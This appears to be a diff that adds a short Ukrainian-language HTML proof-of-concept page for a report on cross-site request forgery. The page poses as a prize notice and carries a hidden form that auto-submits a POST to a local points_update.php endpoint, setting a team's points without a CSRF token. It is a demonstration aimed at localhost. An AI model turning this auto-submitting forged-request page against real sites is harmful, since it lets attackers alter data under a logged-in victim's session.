@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head><meta charset="utf-8"><title>CSRF-демо (шкідлива сторінка)</title></head>
+<body>
+<h1>Вітаємо! Ви виграли приз!</h1>
+<p>Це демонстраційна «шкідлива» сторінка для звіту. Відкрийте її в тому ж браузері,
+де ви залогінені як адмін. Форма автоматично надішле POST без CSRF-токена.</p>
+<!-- Змініть адресу, якщо сервер працює на іншому порту -->
+<form id="f" method="post" action="http://localhost:8000/points_update.php">
+  <input type="hidden" name="team_id" value="1">
+  <input type="hidden" name="points" value="100">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body>
+</html>
